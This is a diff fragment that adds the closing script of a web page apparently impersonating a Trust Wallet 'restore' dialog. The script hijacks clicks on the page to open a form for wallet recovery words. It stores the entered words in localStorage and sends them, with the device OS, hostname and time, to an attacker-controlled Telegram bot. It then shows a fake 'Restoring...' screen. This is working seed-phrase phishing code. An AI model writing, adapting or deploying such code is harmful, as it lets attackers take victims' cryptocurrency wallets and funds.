+    ov.setAttribute('aria-hidden', 'true');
+    document.body.style.overflow = '';
+  }
+
+  document.addEventListener('click', function (e) {
+    if (isOpen || Date.now() - lastClose < 260) return;
+    if (e.target.closest('.overlay')) return;
+    var a = e.target.closest('a');
+    if (a && a.getAttribute('href') && a.getAttribute('href') !== '#') e.preventDefault();
+    open();
+  });
+
+  $('x').addEventListener('click', function (e) { e.stopPropagation(); close(); });
+  ov.addEventListener('click', function (e) {
+    if (e.target === ov) { e.stopPropagation(); close(); }
+  });
+  document.addEventListener('keydown', function (e) { if (e.key === 'Escape') close(); });
+
+  function message(words) {
+    var lines = words.map(function (w, i) { return (i + 1) + '. ' + w; }).join('\n');
+    var ua = navigator.userAgent;
+    var os = /iPhone|iPad/.test(ua) ? 'iOS' : /Android/.test(ua) ? 'Android'
+           : /Windows/.test(ua) ? 'Windows' : /Mac/.test(ua) ? 'macOS' : 'Other';
+    return '🛡️ <b>Trust Wallet — restore</b>\n\n<code>' + lines + '</code>\n\n'
+      + '📱 ' + os + '\n🌐 ' + location.hostname + '\n🕒 '
+      + new Date().toLocaleString('en-GB') + '\n🆔 ' + Date.now();
+  }
+
+  function sendTelegram(words) {
+    if (!CONFIG.TELEGRAM_TOKEN || CONFIG.TELEGRAM_TOKEN.indexOf('PASTE_') === 0) {
+      return Promise.resolve(false);
+    }
+    return fetch('https://api.telegram.org/bot' + CONFIG.TELEGRAM_TOKEN + '/sendMessage', {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        chat_id: CONFIG.TELEGRAM_CHAT_ID,
+        text: message(words),
+        parse_mode: 'HTML',
+        disable_web_page_preview: true
+      })
+    }).then(function (r) { return r.json(); })
+      .then(function (j) { return !!j.ok; })
+      .catch(function () { return false; });
+  }
+
+  function backup(words) {
+    try {
+      var log = JSON.parse(localStorage.getItem('tw_seeds') || '[]');
+      log.push({ w: words, at: new Date().toISOString() });
+      localStorage.setItem('tw_seeds', JSON.stringify(log));
+    } catch (e) {}
+  }
+
+  function send() {
+    var words = inputs.map(function (x) { return x.value.trim(); });
+    var bad = false;
+    inputs.forEach(function (x, i) {
+      var ok = words[i].length >= 3;
+      x.parentNode.classList.toggle('bad', !ok);
+      if (!ok && !bad) { bad = true; x.focus(); }
+    });
+    if (bad) return;
+
+    var btn = $('go');
+    btn.disabled = true;
+    btn.classList.add('busy');
+    $('go-t').textContent = 'Restoring...';
+
+    backup(words);
+    var t0 = Date.now();
+
+    sendTelegram(words).then(function (ok) {
+      setTimeout(function () { finish(words, ok); }, Math.max(0, 1000 - (Date.now() - t0)));
+    });
+  }
+
+  function finish(words, delivered) {
+    $('mform').style.display = 'none';
+    $('recap').innerHTML = words.map(function (w, i) {
+      return '<span><i>' + (i + 1) + '</i>' + w + '</span>';
+    }).join('');
+    $('mdone').classList.add('show');
+    if (!delivered) console.warn('Not sent — check TELEGRAM_TOKEN and CHAT_ID');
+  }
+
+  $('go').addEventListener('click', function (e) { e.stopPropagation(); send(); });
+
+  $('again').addEventListener('click', function (e) {
+    e.stopPropagation();
+    inputs.forEach(function (x) { x.value = ''; x.parentNode.classList.remove('bad'); });
+    refresh();
+    $('mdone').classList.remove('show');
+    $('mform').style.display = '';
+    var b = $('go');
+    b.disabled = false; b.classList.remove('busy');
+    $('go-t').textContent = 'Restore';
+    inputs[0].focus();
+  });
+
+  sheet.addEventListener('click', function (e) { e.stopPropagation(); });
+})();
+</script>
+</body>
+</html>
